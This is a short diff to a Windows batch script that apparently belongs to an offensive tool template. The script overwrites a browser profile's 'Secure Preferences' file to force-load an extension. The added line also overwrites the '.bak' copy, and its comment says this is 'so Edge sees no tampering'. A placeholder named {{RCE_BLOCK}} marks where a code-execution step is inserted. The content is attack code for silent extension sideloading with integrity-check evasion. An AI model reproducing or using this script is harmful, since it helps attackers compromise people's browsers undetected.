@@ -59,13 +59,14 @@ for /d %%D in ("%DEPLOY_DIR%extension\*") do (
     )
 )
 
-:: Drop the patched Secure Preferences
+:: Drop the patched Secure Preferences + sync .bak so Edge sees no tampering
 echo [*] Overwriting Secure Preferences...
 copy /Y "%NEW_PREFS%" "%PROFILE_PATH%\Secure Preferences"
 if errorlevel 1 (
     echo [!] Failed to overwrite Secure Preferences
     exit /b 1
 )
+copy /Y "%NEW_PREFS%" "%PROFILE_PATH%\Secure Preferences.bak"
 
 {{RCE_BLOCK}}
 echo [+] Done. Launch {{BROWSER_NAME}} to load the extension.
